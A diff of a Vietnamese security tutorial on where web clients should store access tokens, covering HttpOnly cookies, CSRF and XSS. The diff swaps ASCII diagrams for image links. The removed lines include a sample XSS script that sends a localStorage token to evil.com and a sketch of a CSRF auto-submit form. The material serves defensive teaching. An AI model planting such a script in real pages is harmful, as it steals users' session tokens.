@@ -29,13 +29,9 @@ Bài xét theo **3 loại client**:
 
 > 🎯 **Mối đe dọa lớn nhất với token đến từ JavaScript.** Bảo vệ được token khỏi JavaScript là **bảo vệ được token**.
 
-```
-   Set-Cookie: access_token=eyJhbGci...; HttpOnly; Secure; SameSite=Lax
-                                         ────────
-                                            │
-                    JavaScript (kể cả script độc hại) ──── X ────► không đọc được cookie
-                    Trình duyệt ───── tự động gửi kèm request ───► Server ✅
-```
+![Cookie HttpOnly: JavaScript không đọc được, trình duyệt tự gửi kèm](images/32-01-httponly-cookie.png)
+
+<sub>Nguồn Mermaid: [images/32-01-httponly-cookie.mmd](images/32-01-httponly-cookie.mmd)</sub>
 
 - Cookie có thể khai báo **`HttpOnly`**, khi đó **JavaScript không truy cập được** cookie đó.
 - Như vậy token được **bảo vệ khỏi JavaScript**.
@@ -45,11 +41,9 @@ Bài xét theo **3 loại client**:
 - Cookie **dễ bị tấn công CSRF** (Cross-Site Request Forgery, xem [bài 01](01-security-concerns.md)).
 - Nhưng có thể **ngăn chặn** nếu **thiết kế web application đúng cách**.
 
-```
-  CSRF: trang độc hại evil.com chứa
-        <form action="https://shop.example.com/api/transfer" method="POST"> ... auto-submit
-        → trình duyệt TỰ ĐỘNG gửi kèm cookie của shop.example.com → server tưởng là user thật
-```
+![CSRF: trình duyệt tự gửi cookie khi trang độc hại auto-submit form](images/32-02-csrf-cookie-auto-send.png)
+
+<sub>Nguồn Mermaid: [images/32-02-csrf-cookie-auto-send.mmd](images/32-02-csrf-cookie-auto-send.mmd)</sub>
 
 ---
 
@@ -59,17 +53,9 @@ Bài xét theo **3 loại client**:
 
 **Lý do 2:** JavaScript có thể dẫn tới tấn công **Cross-Site Scripting (XSS)**:
 
-```
-  Kẻ tấn công chèn script vào trang (vd: qua ô bình luận không được lọc)
-         │
-         ▼
-  <script>
-     fetch("https://evil.com/steal?t=" + localStorage.getItem("access_token"))
-  </script>
-         │
-         ▼
-  MỌI user xem trang đó đều bị gửi token cho kẻ tấn công 💀
-```
+![XSS đánh cắp token trong localStorage](images/32-03-xss-steal-localstorage.png)
+
+<sub>Nguồn Mermaid: [images/32-03-xss-steal-localstorage.mmd](images/32-03-xss-steal-localstorage.mmd)</sub>
 
 - XSS là kiểu tấn công **rất nguy hiểm**: khi xảy ra, nó có thể **xâm hại gần như mọi client** đang kết nối tới ứng dụng.
 - **JavaScript là thủ phạm chính** của kiểu tấn công này.
@@ -86,12 +72,9 @@ Bài xét theo **3 loại client**:
 
 **Giải pháp của bài giảng:**
 
-```
-   SPA đăng nhập ──► nhận token ──► giữ trong BIẾN JavaScript (RAM)
-                                     │
-                                     ├─ dùng suốt phiên SPA
-                                     └─ tải lại trang / đóng tab → token MẤT → đăng nhập lại
-```
+![SPA giữ token trong biến JavaScript (RAM)](images/32-04-spa-token-in-memory.png)
+
+<sub>Nguồn Mermaid: [images/32-04-spa-token-in-memory.mmd](images/32-04-spa-token-in-memory.mmd)</sub>
 
 - Nhận token xong thì **giữ nó trong memory** (một biến trong JavaScript).
 - **Dùng token đó chừng nào phiên SPA còn tồn tại.**
